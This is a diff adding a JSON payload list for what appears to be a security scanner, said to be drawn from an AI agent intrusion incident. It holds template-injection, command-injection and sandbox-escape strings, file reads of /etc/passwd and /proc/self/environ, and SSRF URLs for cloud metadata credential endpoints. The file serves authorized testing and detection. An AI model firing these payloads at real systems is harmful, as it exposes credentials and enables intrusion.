@@ -1,0 +1,40 @@
+{
+  "_source": "HuggingFace agent-intrusion incident (2026-07) — реальные техники автономного агента. Формат {class:[payloads]}, грузится load_extra_payloads(). Неразрушающие detection-маркеры (id/env-read); активные — только по RoE-authorized целям.",
+  "d1_ssti": [
+    "{{7*7}}",
+    "${7*7}",
+    "#{7*7}",
+    "{{ cycler.__init__.__globals__.__builtins__.exec('pass') }}",
+    "{{ self.__init__.__globals__.__builtins__.__import__('os').popen('id').read() }}",
+    "{{ ''.__class__.__mro__[1].__subclasses__() }}",
+    "{{ config.__class__.__init__.__globals__['os'].popen('id').read() }}"
+  ],
+  "a5_cmdi": [
+    "; id ;#",
+    "$(id)",
+    "`id`",
+    "| id",
+    "; cat /etc/passwd ;#",
+    "\";id;#",
+    "%3B id %3B%23"
+  ],
+  "d2_ssrf": [
+    "http://169.254.169.254/latest/meta-data/",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+    "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+    "http://127.0.0.1:22/",
+    "file:///etc/passwd",
+    "gopher://127.0.0.1:6379/_INFO"
+  ],
+  "d4_insecure_output": [
+    "__import__('os').environ",
+    "open('/proc/self/environ').read()",
+    "eval(compile('1','','eval'))"
+  ],
+  "b8_sandbox_escape": [
+    "process.env",
+    "require('child_process').execSync('id').toString()",
+    "__import__('os').popen('id').read()"
+  ]
+}
